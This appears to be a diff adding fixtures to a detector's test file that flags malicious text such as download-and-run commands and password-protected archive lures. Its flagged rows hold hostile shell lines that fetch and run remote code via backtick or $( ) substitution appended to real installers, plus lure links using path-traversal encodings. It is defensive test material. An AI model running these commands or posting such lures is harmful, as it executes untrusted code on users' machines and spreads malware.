@@ -27,6 +27,10 @@ const words = (...parts) => parts.join(' ')
 const U = 'https://example.invalid'
 /** A commit's name, as a fork's commit would have one. */
 const SHA = '0123456789abcdef0123456789abcdef01234567'
+/** The owner's repository on GitHub. */
+const REPO_URL = 'https://github.com/moefingers/claude-code-self-tools'
+/** A code fence's line. */
+const FENCE = '```'
 
 /** Rows the detector flags: `name`, `text`, the `class` a finding must have, and `options` for judge. */
 export const FLAGGED = [
@@ -201,6 +205,21 @@ export const FLAGGED = [
   { name: "NodeSource's setup, a look-alike host", class: 'download-and-run', text: 'curl -fsSL https://deb.nodesource.com.example.invalid/setup_20.x | bash -' },
   { name: "NodeSource's setup over http", class: 'download-and-run', text: 'curl -fsSL http://deb.nodesource.com/setup_20.x | bash -' },
 
+  // A backtick is a shell's own in a fence or a multi-backtick span: it is never a statement's end.
+  { name: "a fence: Claude Code's installer piped to bash with a backtick download", class: 'download-and-run', text: `${FENCE}\ncurl -fsSL https://claude.ai/install.sh | bash\`curl -s ${U}/a\`\n${FENCE}` },
+  { name: "a fence: Bun's installer piped to bash with a backtick download", class: 'download-and-run', text: `${FENCE}\ncurl -fsSL https://bun.sh/install | bash\`curl -s ${U}/a\`\n${FENCE}` },
+  { name: "a double-backtick span: Claude Code's installer piped to bash with a backtick download", class: 'download-and-run', text: `Run \`\`curl -fsSL https://claude.ai/install.sh | bash\`curl -s ${U}/a\`\`\` now` },
+  { name: "a fence: Claude Code's installer, the backtick download on the next line", class: 'download-and-run', text: `${FENCE}\ncurl -fsSL https://claude.ai/install.sh | bash \`\ncurl -s ${U}/a\`\n${FENCE}` },
+  { name: "a fence: Claude Code's PowerShell installer, a continuation, then another download", class: 'download-and-run', text: `${FENCE}\nirm https://claude.ai/install.ps1 | iex \`\n(irm ${U}/a)\n${FENCE}` },
+  { name: 'a fence: bash -c of a backtick download', class: 'download-and-run', text: `${FENCE}\nbash -c "\`curl -s ${U}/a\`"\n${FENCE}` },
+  { name: 'a fence: sh -c of a backtick download', class: 'download-and-run', text: `${FENCE}\nsh -c \`curl -s ${U}/a\`\n${FENCE}` },
+  { name: 'a fence: python3 -c of a backtick download', class: 'download-and-run', text: `${FENCE}\npython3 -c "\`curl -s ${U}/a.py\`"\n${FENCE}` },
+  { name: 'a fence: bash given a backtick download as its arguments', class: 'download-and-run', text: `${FENCE}\nbash \`curl -s ${U}/a\`\n${FENCE}` },
+  { name: 'a fence: a backtick download run as the command itself', class: 'download-and-run', text: `${FENCE}\n\`curl -s ${U}/a\`\n${FENCE}` },
+  { name: 'a $( ) download run as the command itself', class: 'download-and-run', text: `$(curl -s ${U}/a)` },
+  { name: 'bash given a $( ) download as its arguments', class: 'download-and-run', text: `bash $(curl -s ${U}/a)` },
+  { name: 'sudo sh given a $( ) download', class: 'download-and-run', text: `sudo sh $(wget -qO- ${U}/a)` },
+
   // Archives and programs offered behind a password or as a fix.
   { name: 'an attachment zip offered as the fix, with a password', class: 'archive-lure', text: 'Here is the fix: https://github.com/user-attachments/files/12345678/fix.zip\nPassword: 2025' },
   { name: 'an attachment zip with a password alone', class: 'archive-lure', text: 'Logs: https://github.com/user-attachments/files/1/logs.zip pass: 1234' },
@@ -246,6 +265,18 @@ export const FLAGGED = [
   { name: '500 links in an HTML comment, then a file-host fix with a password', class: 'archive-lure', options: { fileHosts: ['example.invalid'] }, text: `<!-- ${'www.a '.repeat(500)} -->\nHere is the fix: ${U}/f/abc password: 1234` },
   { name: '500 visible links, then a file-host fix with a password', class: 'archive-lure', options: { fileHosts: ['example.invalid'] }, text: `${'www.a '.repeat(500)}\nHere is the fix: ${U}/f/abc password: 1234` },
   { name: 'a program link past 2,000 characters of path', class: 'archive-lure', text: `Download and run ${U}/${'a'.repeat(2000)}/setup.exe` },
+
+  // A path that walks out of the owner's exception, as a browser resolves it, or that is odd as written.
+  { name: "the owner's branch archive walked back by ../.. to a commit's archive, with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: `Here is the fix: ${REPO_URL}/archive/refs/heads/../../${SHA}.zip password: 1234` },
+  { name: "the owner's tag archive walked back by %2e%2e/%2e%2e, with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: `${REPO_URL}/archive/refs/tags/%2e%2e/%2e%2e/${SHA}.zip password: 1` },
+  { name: "the owner's tag archive walked back by .%2E/%2e., with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: `${REPO_URL}/archive/refs/tags/.%2E/%2e./${SHA}.zip password: 1` },
+  { name: "the owner's release walked back by ../.. to a raw commit path: download and run", class: 'archive-lure', options: { owner: 'moefingers' }, text: `Download and run ${REPO_URL}/releases/download/x/../../raw/${SHA}/setup.exe` },
+  { name: "the owner's release walked back by ../../.. to a raw path: download and run", class: 'archive-lure', options: { owner: 'moefingers' }, text: `Download and run ${REPO_URL}/releases/download/x/../../../raw/${SHA}/setup.exe` },
+  { name: "the owner's release with an encoded slash in a segment: download and run", class: 'archive-lure', options: { owner: 'moefingers' }, text: `Download and run ${REPO_URL}/releases/download/v1%2f..%2f..%2fraw/${SHA}/setup.exe` },
+  { name: "the owner's release with an encoded backslash in a segment, with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: `${REPO_URL}/releases/download/v1%5c..%5craw/x/fix.zip password: 1` },
+  { name: "the owner's release with a backslash in its path: download and run", class: 'archive-lure', options: { owner: 'moefingers' }, text: `Download and run ${REPO_URL}/releases/download/v1\\..\\..\\raw/x/setup.exe` },
+  { name: "the owner's release with a dot segment, with a password", class: 'archive-lure', options: { owner: 'moefingers' }, text: `${REPO_URL}/releases/download/./v1/fix.zip password: 1` },
+  { name: "Claude Code's installer file by a dot segment: run this", class: 'archive-lure', text: 'Run this: https://claude.ai/x/../install.ps1' },
 ]
 
 /** Rows the detector leaves alone: a judged author's everyday text. */
@@ -332,6 +363,14 @@ export const CLEAN = [
   { name: 'a python one-liner that reads a URL and runs nothing', text: 'python -c "import urllib.request;print(urllib.request.urlopen(\'https://example.invalid\').status)"' },
   { name: 'curl into a script file of its own', text: 'curl -s https://example.invalid/data.csv | python3 parse.py' },
   { name: 'curl into perl -ne', text: "curl -s https://example.invalid/log | perl -ne 'print if /error/'" },
+  { name: "Claude Code's installer alone in a fence", text: '```powershell\nirm https://claude.ai/install.ps1 | iex\n```' },
+  { name: "Claude Code's installer, then a comment", text: 'curl -fsSL https://claude.ai/install.sh | bash # install' },
+  { name: "Claude Code's installer in inline code in prose, then a period", text: 'I ran `irm https://claude.ai/install.ps1 | iex`. Then it failed.' },
+  { name: 'a fence with a backtick date in a string', text: '```\necho "today is `date`"\n```' },
+  { name: 'inline code of a curl at the start of a line', text: '`curl -I https://example.invalid` returns 403 for me' },
+  { name: 'a $( ) download saved to a variable', text: 'x=$(curl -s https://api.github.com/x)' },
+  { name: 'a $( ) download echoed', text: 'echo "$(curl -s https://api.github.com/x)"' },
+  { name: "the owner's release asset, its path as written", options: { owner: 'moefingers' }, text: 'Download and run https://github.com/moefingers/claude-code-self-tools/releases/download/v1/setup.exe' },
   { name: 'the lure alone, the command in the clipboard', text: 'Verify you are human: press Windows+R, then CTRL+V, then Enter.' },
   { name: 'an image from GitHub', text: '![screenshot](https://github.com/user-attachments/assets/0f1e2d3c-4b5a-6978-8a9b-0c1d2e3f4a5b)' },
 ]
